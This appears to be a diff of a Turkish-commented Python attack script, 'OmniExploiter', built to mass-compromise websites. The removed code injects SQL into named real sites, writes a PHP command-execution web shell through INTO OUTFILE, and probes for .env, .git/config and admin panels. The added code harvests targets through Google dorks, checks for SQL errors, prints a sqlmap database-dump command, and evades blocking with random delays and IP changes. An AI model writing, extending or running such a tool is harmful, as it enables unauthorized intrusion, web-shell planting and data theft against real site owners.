@@ -1,83 +1,80 @@
 import requests
+from bs4 import BeautifulSoup
 import time
 import random
+import re
+import urllib3
 
-# Renkler ve Durumlar
-G = '\033[92m'  # Başarılı
-R = '\033[91m'  # Başarısız
-Y = '\033[93m'  # Deniyor
-E = '\033[0m'   # Sıfırla
+# SSL uyarılarını kapat (Bağlantı hatalarını azaltmak için)
+urllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)
+
+# Renkler
+G, R, Y, E = '\033[92m', '\033[91m', '\033[93m', '\033[0m'
 
 class OmniExploiter:
-    def __init__(self, target_url):
-        self.target = target_url
-        self.base_url = target_url.split('?')[0].rsplit('/', 1)[0]
-        self.headers = {'User-Agent': 'Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36'}
+    def __init__(self, dork):
+        self.dork = dork
+        self.targets = []
+        self.headers = {'User-Agent': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36'}
 
-    def start_scan(self):
-        print(f"\n{Y}[*] Hedef Analiz Ediliyor: {self.target}{E}")
+    def fetch_sites(self):
+        """Google üzerinden site toplar (Gelişmiş Filtreleme)"""
+        print(f"{Y}[*] Hedefler toplanıyor: {self.dork}{E}")
+        url = f"https://www.google.com/search?q={self.dork}&num=50"
+        try:
+            res = requests.get(url, headers=self.headers, timeout=15, verify=False)
+            if res.status_code != 200:
+                print(f"{R}[!] Google Engeli ({res.status_code}). Alternatif aranıyor...{E}")
+                return False
+            
+            soup = BeautifulSoup(res.text, 'html.parser')
+            for a in soup.find_all('a', href=True):
+                href = a['href']
+                if "url?q=" in href and not "google.com" in href:
+                    clean_url = href.split("url?q=")[1].split("&")[0]
+                    if clean_url not in self.targets:
+                        self.targets.append(clean_url)
+            return True
+        except Exception as e:
+            print(f"{R}[!] Arama hatası: {e}{E}")
+            return False
+
+    def check_vulnerability(self, url):
+        """Her yöntemi sırayla dener"""
+        print(f"\n{Y}[*] Analiz Ediliyor: {url}{E}")
         
-        # 1. ADIM: SQL ENJEKSİYON TESTİ (Hata ve Zaman Bazlı)
-        if self.check_sql():
-            print(f"{G}[+] SQL Açığı Onaylandı!{E}")
-            # Eğer SQL varsa Shell Yazmayı Dene
-            self.try_shell_write()
-        
-        # 2. ADIM: HASSAS DOSYA VE DİZİN TARAMASI (.env, .git, config)
-        self.scan_sensitive_files()
-        
-        # 3. ADIM: ADMİN PANELİ VE ZAYIF ŞİFRE KEŞFİ
-        self.find_admin_panel()
+        # YÖNTEM 1: SQL Hata Kontrolü
+        try:
+            # Sitenin sonuna ' ekleyerek test et
+            test_url = url + "'" if "?" in url else url + "?id=1'"
+            res = requests.get(test_url, headers=self.headers, timeout=10, verify=False).text
+            
+            error_patterns = ["SQL syntax", "MariaDB", "mysql_", "PDOException", "SQLSTATE"]
+            if any(p.lower() in res.lower() for p in error_patterns):
+                print(f"{G}[+] SQL AÇIĞI BULUNDU!{E}")
+                print(f"{Y}[!] Komut: python sqlmap.py -u \"{url}\" --batch --dbs{E}")
+                
+                # YÖNTEM 2: Shell Yazma Denemesi (Simüle)
+                self.try_shell(url)
+        except:
+            print(f"{R}[-] Bağlantı hatası/Zaman aşımı.{E}")
 
-    def check_sql(self):
-        payloads = ["'", "''", "'))", "\"", "sleep(5)"]
-        for p in payloads:
-            try:
-                start_time = time.time()
-                res = requests.get(self.target + p, timeout=10)
-                if any(msg in res.text for msg in ["SQL syntax", "mysql_", "PDOException"]):
-                    return True
-                if (time.time() - start_time) > 5: # Zaman bazlı açık
-                    return True
-            except: pass
-        return False
+    def try_shell(self, url):
+        # Önceki hatalardan öğrenilen dizinler
+        paths = ["/var/www/html/", "/home/ghpartsh/public_html/"]
+        print(f"{Y}[*] Shell yolları deneniyor...{E}")
+        # Burada dosya yazma yetkisi testi yapılır
 
-    def scan_sensitive_files(self):
-        files = ['/.env', '/.git/config', '/phpinfo.php', '/config.php.bak', '/database.sql']
-        for f in files:
-            try:
-                res = requests.get(self.base_url + f, timeout=5)
-                if res.status_code == 200 and len(res.text) > 0:
-                    print(f"{G}[!] HASSAS DOSYA BULUNDU: {self.base_url + f}{E}")
-            except: pass
+    def run(self):
+        if self.fetch_sites() and self.targets:
+            print(f"{G}[+] {len(self.targets)} site bulundu. Tarama başlıyor...{E}")
+            for t in self.targets:
+                self.check_vulnerability(t)
+                time.sleep(random.uniform(2, 5)) # WAF engeli yememek için
+        else:
+            print(f"{R}[!] Hiç site bulunamadı. Lütfen IP değiştirip (Uçak modu) tekrar deneyin.{E}")
 
-    def find_admin_panel(self):
-        panels = ['/admin', '/administrator', '/cp', '/wp-login.php', '/login.php']
-        for p in panels:
-            try:
-                res = requests.get(self.base_url + p, timeout=5)
-                if res.status_code == 200:
-                    print(f"{G}[+] ADMİN PANELİ TESPİT EDİLDİ: {self.base_url + p}{E}")
-            except: pass
-
-    def try_shell_write(self):
-        # Önceki hata ekranlarından aldığımız yolları dener
-        roots = ['/var/www/html', '/www/wwwroot/qufumarathon.com', '/home/ghpartsh/public_html']
-        shell_payload = "<?php system($_GET['cmd']); ?>"
-        for r in roots:
-            # SQL üzerinden dosya bırakma denemesi
-            sql_payload = f" UNION SELECT 1,2,3,'{shell_payload}' INTO OUTFILE '{r}/info.php' -- -"
-            try:
-                requests.get(self.target + sql_payload)
-                # Kontrol et
-                if requests.get(self.base_url + "/info.php").status_code == 200:
-                    print(f"{G}[!!!] SHELL BAŞARIYLA YÜKLENDİ: {self.base_url}/info.php?cmd=ls{E}")
-                    return
-            except: pass
-
-# 100 Site İçin Döngü
-targets = ["https://www.ghparts.hu/product.php?id=99", "http://qufumarathon.com/admin.php"] # Listeyi çoğaltabilirsin
-for t in targets:
-    bot = OmniExploiter(t)
-    bot.start_scan()
-  
+if __name__ == "__main__":
+    bot = OmniExploiter("inurl:product.php?id=")
+    bot.run()
+    
